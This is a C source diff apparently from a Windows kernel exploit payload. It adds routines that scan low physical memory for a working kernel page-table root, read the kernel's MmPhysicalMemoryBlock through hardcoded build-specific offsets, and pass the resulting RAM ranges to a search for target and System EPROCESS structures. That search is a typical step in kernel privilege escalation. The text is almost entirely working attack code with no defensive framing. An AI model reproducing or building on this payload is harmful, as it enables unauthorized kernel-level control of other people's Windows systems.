@@ -434,6 +434,15 @@ static u64 find_target_eprocess_direct(engine_ctx* ctx, engine_ops* ops,
         bases[i] = (u64)mm_runs[i].base * 0x1000ull;
         sizes[i] = (u64)mm_runs[i].count * 0x1000ull;
     }
+    if (g_ctx.range_count > 0) {          /* true per-boot Mm runs win */
+        n = 0;
+        for (unsigned i = 0; i < g_ctx.range_count && n < SCAN_MAX_RANGES; i++) {
+            if (g_ctx.ranges[i].size == 0) continue;
+            bases[n] = g_ctx.ranges[i].base;
+            sizes[n] = g_ctx.ranges[i].size;
+            n++;
+        }
+    }
     /* prefer the runtime-discovered Mm runs (per-boot): they exclude the
        GPU BAR apertures that hang the machine when read */
     if (g_ctx.range_count > 0) {
@@ -630,6 +639,65 @@ static int discover_mm_runs(engine_ctx* ctx, engine_ops* ops, u64 nt_base,
         return 1;
     }
     return 0;
+}
+
+/* ---- V3 bootstrap: the boot page tables live at low physical RAM
+   (the System CR3 = 0x1AE000-class on every observed boot). Scan
+   [0x100000, 0x200000) for a page whose tables translate ntoskrnl to an
+   MZ image — that page is a working kernel CR3. Through it, read
+   MmPhysicalMemoryBlock (nt + psi_rva + 0xD8 on 26200/26300) and return
+   the true per-boot RAM runs. */
+static u64 find_boot_cr3(engine_ctx* ctx, engine_ops* ops, u64 nt_base) {
+    for (u64 page = 0x100000; page < 0x200000; page += 0x1000) {
+        u64 pa2 = 0;
+        if (!walk_validated(ctx, ops, page, nt_base, &pa2) || pa2 == 0)
+            continue;
+        u8 mz[2] = { 0, 0 };
+        if (engine_phys_copy(ctx, ops, pa2, mz, 2, 0) != ENGINE_OK)
+            continue;
+        if (mz[0] == 'M' && mz[1] == 'Z')
+            return page;
+    }
+    return 0;
+}
+
+static int get_true_mm_runs(engine_ctx* ctx, engine_ops* ops, u64 nt_base,
+                            u32 psi_rva, u64 ram_upper,
+                            u64* bases, u64* sizes, int max_ranges) {
+    u64 cr3 = find_boot_cr3(ctx, ops, nt_base);
+    if (g_prm) g_prm->out_dbg[46] = (u8)(cr3 ? 1 : 0);
+    if (!cr3) return 0;
+    /* MmPhysicalMemoryBlock pointer: psi_rva + 0xD8 (26200 + 26300 verified) */
+    u64 ptr = 0;
+    if (!read_kernel_va(ctx, ops, cr3, nt_base + psi_rva + 0xD8, &ptr, 8))
+        return 0;
+    if (g_prm) g_prm->out_dbg[47] = (u8)((ptr >> 48) == 0xFFFF);
+    if ((ptr >> 48) != 0xFFFF)
+        return 0;
+    u8 blk[264];
+    if (!read_kernel_va(ctx, ops, cr3, ptr, blk, sizeof(blk)))
+        return 0;
+    u32 cnt = *(u32*)blk;
+    if (cnt == 0 || cnt > 32) return 0;
+    u64 total_limit = ram_upper ? ram_upper / 0x1000 : 0;
+    u64 sum = 0, prev_end = 0;
+    int n = 0;
+    for (u32 i = 0; i < cnt; i++) {
+        u32 b = *(u32*)(blk + 8 + 8 * i);
+        u32 c = *(u32*)(blk + 12 + 8 * i);
+        if (c == 0 || b < prev_end || b >= 0x10000000u || c > 0x1000000u)
+            return 0;
+        prev_end = b + c;
+        sum += c;
+        if (n < max_ranges) {
+            bases[n] = (u64)b * 0x1000ull;
+            sizes[n] = (u64)c * 0x1000ull;
+            n++;
+        }
+    }
+    if (total_limit && (sum > total_limit || sum < total_limit / 2))
+        return 0;
+    return n;
 }
 
 /* ---- ARTIC-faithful System-EPROCESS bootstrap ----
@@ -1220,6 +1288,21 @@ static void payload_body(robrun_params* prm) {
     prm->out_identity_va = g_ctx.identity_va;
     prm->out_status = 124;
 
+    {
+        /* V3: the true per-boot RAM runs via the boot CR3 + MmPhysicalMemoryBlock */
+        static u64 rb[32], rs[32];
+        int nr = get_true_mm_runs(&g_ctx, &g_ops, prm->nt_base, prm->psi_rva,
+                                  prm->ram_upper, rb, rs, 32);
+        if (g_prm) g_prm->out_dbg[46] = (u8)(nr > 0 ? nr : 0);
+        if (nr > 0) {
+            g_ctx.range_count = 0;
+            for (int i = 0; i < nr && i < ENGINE_MAX_RANGES; i++) {
+                g_ctx.ranges[g_ctx.range_count].base = rb[i];
+                g_ctx.ranges[g_ctx.range_count].size = rs[i];
+                g_ctx.range_count++;
+            }
+        }
+    }
     {
         u64 t_dtb = 0, t_phys = 0;
         g_sys_cr3 = find_system_eprocess(&g_ctx, &g_ops, prm->nt_base, prm->psi_rva,
